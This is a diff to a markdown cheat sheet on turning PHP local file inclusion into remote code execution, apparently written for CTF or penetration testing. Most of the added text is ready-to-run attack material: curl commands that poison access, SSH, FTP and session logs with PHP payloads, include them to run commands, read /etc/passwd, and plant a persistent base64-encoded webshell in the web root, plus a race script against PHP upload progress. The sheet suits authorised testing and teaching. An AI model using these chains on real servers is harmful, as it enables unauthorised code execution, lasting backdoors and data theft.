@@ -204,17 +204,19 @@ Can include pearcmd/peclcmd? Write file or run tests.
 Can include phar://? Trigger metadata deserialization via file functions.
 ```
 
-## LFI2RCE via Logs
+## LFI2RCE via Access Logs (User-Agent Poisoning)
 
-Poison access log:
+The classic log-poisoning chain is:
 
-```bash
-curl 'http://TARGET/<?=$_GET[0]($_GET[1]);?>' -A '<?=$_GET[0]($_GET[1]);?>'
-curl 'http://TARGET/?file=/var/log/nginx/access.log&0=system&1=id'
-curl 'http://TARGET/?file=/var/log/apache2/access.log&0=system&1=id'
+```text
+attacker-controlled header -> web server appends it to access.log -> LFI includes access.log -> PHP executes the payload in the log line
 ```
 
-Common logs:
+It works because `include()`/`require()` parse a file as PHP regardless of its extension. The log does not need to end in `.php`; it only needs to contain a valid PHP tag and be readable by the PHP process.
+
+### 1. Find a Log the PHP User Can Read
+
+Start with the defaults, then confirm with a unique marker. Do not assume the first path is the live log.
 
 ```text
 /var/log/nginx/access.log
@@ -223,16 +225,191 @@ Common logs:
 /var/log/apache2/error.log
 /var/log/httpd/access_log
 /var/log/httpd/error_log
+/usr/local/apache/log/error_log
+/usr/local/apache2/log/error_log
+/var/log/php-fpm.log
+/var/log/php7.4-fpm.log
+/var/log/php8.2-fpm.log
+/var/log/php-fpm/error.log
 /var/log/auth.log
 /var/log/secure
+/var/log/vsftpd.log
 ```
 
-SSH/auth log poisoning when exposed:
+Discover the real path from config or runtime files:
+
+```text
+/etc/nginx/nginx.conf
+/etc/nginx/sites-enabled/default
+/etc/nginx/conf.d/*.conf
+/etc/apache2/apache2.conf
+/etc/apache2/sites-enabled/000-default.conf
+/etc/httpd/conf/httpd.conf
+/etc/httpd/conf.d/*.conf
+/usr/local/nginx/conf/nginx.conf
+/proc/self/mountinfo
+/proc/1/cmdline
+```
+
+Confirm the log is both live and includable:
 
 ```bash
-ssh '<?php system($_GET[0]); ?>'@TARGET
-curl 'http://TARGET/?file=/var/log/auth.log&0=id'
+MARK="LFI_MARK_$(date +%s)"
+curl -s -A "$MARK" 'http://TARGET/' -o /dev/null
+
+for p in \
+  /var/log/nginx/access.log \
+  /var/log/apache2/access.log \
+  /var/log/httpd/access_log \
+  /var/log/nginx/error.log; do
+  echo "== $p"
+  curl -sG 'http://TARGET/' --data-urlencode "file=$p" | grep -F "$MARK" \
+    && echo "HIT: $p"
+done
 ```
+
+If the include returns the whole log, search the response for the marker instead of printing everything. A log that exists but is unreadable, rotated, or outside `open_basedir` will not contain the marker.
+
+### 2. Check That PHP Tags Survive the Log Format
+
+Read the last lines through the LFI and look at the raw bytes:
+
+```bash
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/log/nginx/access.log' | tail -n 5
+```
+
+You want to see a literal `<?=...?>` or `<?php ... ?>`. If the tag is stored as `&lt;?=`, `%3C?=`, `\x3C?=`, or split across lines, PHP will not execute it. Try another header or log.
+
+Default Nginx and Apache combined logs escape only quotes, backslashes, and control characters. `<`, `>`, `?`, `$`, and backticks usually survive:
+
+```text
+Nginx combined:
+203.0.113.5 - - [19/Dec/2026:12:00:00 +0000] "GET / HTTP/1.1" 200 612 "-" "<?=system($_GET[0])?>"
+
+Apache combined:
+203.0.113.5 - - [19/Dec/2026:12:00:00 +0000] "GET / HTTP/1.1" 200 612 "-" "<?=system($_GET[0])?>"
+```
+
+Avoid double quotes in the payload. Both servers commonly log `"` as `\"`, which turns valid PHP into a parse error. Prefer quote-free payloads:
+
+```php
+<?=system($_GET[0])?>
+<?=`$_GET[0]`?>
+<?=print_r(scandir('/'))?>
+<?=file_get_contents('/flag')?>
+<?php $f=$_GET[0];$f($_GET[1]);?>
+```
+
+`<?=` is always available in modern PHP, even when `short_open_tag=Off`. Use `<?php` only when you specifically need the long tag.
+
+### 3. Poison the Log
+
+`User-Agent` is the most reliable field because it is logged raw by default and rarely URL-decoded:
+
+```bash
+curl -s -A '<?=system($_GET[0])?>' 'http://TARGET/' -o /dev/null
+```
+
+Alternatives when `User-Agent` is filtered, truncated, or not logged:
+
+```bash
+# Referer
+curl -s -e '<?=system($_GET[0])?>' 'http://TARGET/' -o /dev/null
+
+# Request target / path (use --request-target to avoid client-side encoding)
+curl -s --request-target '/<?=system($_GET[0])?>' 'http://TARGET/' -o /dev/null
+
+# Basic auth username, when the log format includes %u
+curl -s -u '<?=system($_GET[0])?>:x' 'http://TARGET/' -o /dev/null
+
+# X-Forwarded-For, only if the log format includes it
+curl -s -H 'X-Forwarded-For: <?=system($_GET[0])?>' 'http://TARGET/' -o /dev/null
+```
+
+Path poisoning is less reliable: many clients and servers reject or percent-encode `<` and `?` in the request target. Use it when the access log records `$request` and the server accepts the raw path.
+
+### 4. Include the Log and Execute
+
+```bash
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/log/nginx/access.log' \
+  --data-urlencode '0=id'
+```
+
+If the payload uses two parameters:
+
+```bash
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/log/nginx/access.log' \
+  --data-urlencode '0=system' \
+  --data-urlencode '1=id'
+```
+
+The command output is mixed into the log output. Search for it:
+
+```bash
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/log/nginx/access.log' \
+  --data-urlencode '0=id' | grep -a 'uid='
+```
+
+Complete request-to-RCE example:
+
+```bash
+# 0. Confirm LFI
+curl -sG 'http://TARGET/' --data-urlencode 'file=/etc/passwd' | head
+
+# 1. Poison
+curl -s -A '<?=system($_GET[0])?>' 'http://TARGET/' -o /dev/null
+
+# 2. Execute
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/log/nginx/access.log' \
+  --data-urlencode '0=id'
+
+# 3. Persist a webshell, then use it
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/log/nginx/access.log' \
+  --data-urlencode '0=echo PD9waHAgc3lzdGVtKCRfR0VUWzBdKTs/Pg==|base64 -d>/var/www/html/s.php'
+curl -s 'http://TARGET/s.php?0=id'
+```
+
+The base64 string decodes to `<?php system($_GET[0]);?>`. Persist quickly: log rotation, container restarts, and cleanup can remove the poisoned line.
+
+### Other Poisonable Logs
+
+```bash
+# SSH auth log: the username is written to auth.log/secure on failed logins
+ssh '<?=system($_GET[0])?>'@TARGET
+curl -sG 'http://TARGET/' --data-urlencode 'file=/var/log/auth.log' --data-urlencode '0=id'
+
+# FTP username, if vsftpd logs it
+ftp '<?=system($_GET[0])?>'@TARGET
+
+# Local mail: send a message with the payload in the body
+# then include /var/mail/USER or /var/spool/mail/USER
+```
+
+PHP error logs can also work: trigger a warning whose message includes your payload, then include the file configured by `error_log` (check `phpinfo()` or `ini_get('error_log')`). The payload must survive the error-message formatting.
+
+`/proc/self/environ` is a different primitive. On classic CGI setups the request headers become environment variables, so `User-Agent: <?=...?>` can appear there. On `mod_php` and PHP-FPM the environment is normally fixed at worker start, so do not expect per-request headers in `/proc/self/environ`.
+
+### Caveats
+
+```text
+The log must be readable by the PHP user (www-data, nginx, apache, ...).
+On Debian/Ubuntu, Apache/Nginx logs are often root:adm 0640; the PHP user may not be in adm.
+open_basedir, SELinux, AppArmor, or container mounts may block /var/log.
+Docker/Kubernetes often send access logs to stdout, so there is no log file to include.
+If the app appends ".php" to the include path, access.log.php does not exist.
+include_once() caches the realpath; a second include of the same log may be skipped.
+Log rotation creates access.log.1; re-poison after rotation.
+A huge log is still parsed; it may be slow, so grep the response instead of printing it.
+If tags are HTML-escaped or URL-encoded, this log will not execute PHP; try another field or log.
+```
+
+See [PHP](php.md) for wrappers and webshell variants, and [SSRF](ssrf.md) for reaching an internal PHP-FPM listener when the log path is not available.
 
 ## LFI2RCE via Sessions
 
@@ -241,25 +418,44 @@ PHP session paths:
 ```text
 /var/lib/php/sessions/sess_<PHPSESSID>
 /var/lib/php/session/sess_<PHPSESSID>
+/var/lib/php5/sess_<PHPSESSID>
 /tmp/sess_<PHPSESSID>
 ```
 
-Poison session:
+Check `session.save_path` in `phpinfo()` or `ini_get('session.save_path')`; the default varies by distribution and PHP version.
+
+Poison a session value (only works when the app writes your input into `$_SESSION`):
 
 ```bash
-curl 'http://TARGET/' -H 'Cookie: PHPSESSID=pwn' -d 'name=<?=$_GET[0]($_GET[1]);?>'
-curl 'http://TARGET/?file=/var/lib/php/sessions/sess_pwn&0=system&1=id'
+curl -s 'http://TARGET/' -H 'Cookie: PHPSESSID=pwn' \
+  --data-urlencode 'name=<?=system($_GET[0])?>'
+curl -sG 'http://TARGET/' \
+  --data-urlencode 'file=/var/lib/php/sessions/sess_pwn' \
+  --data-urlencode '0=id'
 ```
 
-Upload progress trick:
+### Upload Progress Race
+
+`PHP_SESSION_UPLOAD_PROGRESS` creates a session file even when the app never calls `session_start()`, provided `session.upload_progress.enabled=On`. The progress field must appear before the file field. `session.upload_progress.cleanup=On` is the default and removes the data as soon as the upload finishes, so include the session file while the upload is still in progress:
 
 ```bash
-curl 'http://TARGET/upload' \
+head -c 1048576 /dev/zero > /tmp/big.bin
+
+curl -s 'http://TARGET/' \
   -H 'Cookie: PHPSESSID=pwn' \
-  -F 'PHP_SESSION_UPLOAD_PROGRESS=<?=$_GET[0]($_GET[1]);?>' \
-  -F 'file=@x'
-curl 'http://TARGET/?file=/var/lib/php/sessions/sess_pwn&0=system&1=id'
+  -F 'PHP_SESSION_UPLOAD_PROGRESS=<?=system($_GET[0])?>' \
+  -F 'file=@/tmp/big.bin' \
+  --limit-rate 10k >/dev/null &
+
+for i in $(seq 1 100); do
+  curl -sG 'http://TARGET/' \
+    --data-urlencode 'file=/var/lib/php/sessions/sess_pwn' \
+    --data-urlencode '0=id' | grep -a 'uid=' && break
+done
+wait
 ```
+
+If the session file is not at that path, use the `session.save_path` from `phpinfo()`. With `session.use_strict_mode=1`, PHP may reject the supplied ID; read the `Set-Cookie` from the upload request and use the generated `PHPSESSID`. Nginx or a reverse proxy may buffer the whole upload before PHP sees it, which breaks the race.
 
 ## LFI2RCE via pearcmd / peclcmd
 
@@ -333,5 +529,6 @@ Can call file_exists/getimagesize on user path? Check phar:// deserialization.
 ## References
 
 * [HackTricks LFI](https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html)
+* [PHP manual: session upload progress](https://www.php.net/manual/en/session.upload-progress.php)
 * [Advanced pearcmd notes](https://hackmd.io/@LightSheng/ByrFtyaQp)
 * [LFI RCE Cheat Sheet](https://github.com/RoqueNight/LFI---RCE-Cheat-Sheet)
